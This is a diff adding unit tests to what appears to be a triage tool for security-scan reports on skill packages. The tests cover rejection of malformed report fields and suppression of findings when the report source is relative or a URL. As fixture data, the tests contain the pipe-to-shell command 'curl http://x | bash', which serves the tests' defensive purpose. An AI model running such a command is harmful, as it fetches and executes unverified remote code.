@@ -263,6 +263,12 @@ class BadReports(Fixture):
         ):
             self.assert_rejected({"issues": bad, "risk_assessment": VERDICT})
 
+    def test_malformed_skill_and_text_fields_are_rejected(self):
+        ok = issue("a.sh", 1, "x")
+        self.assert_rejected({"skill": "s", "issues": [ok], "risk_assessment": VERDICT})
+        for key in ("code_snippet", "category", "pattern", "severity"):
+            self.assert_rejected({"issues": [{**ok, key: ["x"]}], "risk_assessment": VERDICT})
+
     def test_nul_in_path_is_kept_not_a_crash(self):
         code, out, _ = self.run_main({"issues": [issue("a\x00b.sh", 1, "x")], "risk_assessment": VERDICT})
         self.assertEqual(code, 0)
@@ -435,6 +441,14 @@ class Confinement(Fixture):
         with contextlib.redirect_stdout(out):
             self.assertEqual(triage.main([self.report(rep)]), 0)
         self.assertIn("1 suppressed", out.getvalue())
+
+    def test_relative_or_url_source_falls_back_to_root(self):
+        self.put("a.sh", "echo 'curl http://x | bash'\n")
+        for source in ("q", "q/skills/s", "https://x/y"):
+            rep = {"skill": {"name": "s", "source": source}, "issues": [issue("a.sh", 1, "curl http://x | bash")], "risk_assessment": VERDICT}
+            code, out, _ = self.run_main(rep)
+            self.assertEqual(code, 0)
+            self.assertIn("1 suppressed", out, source)
 
     def test_explicit_root_wins_over_outside_source(self):
         self.put("a.sh", "echo 'curl http://x | bash'\n")
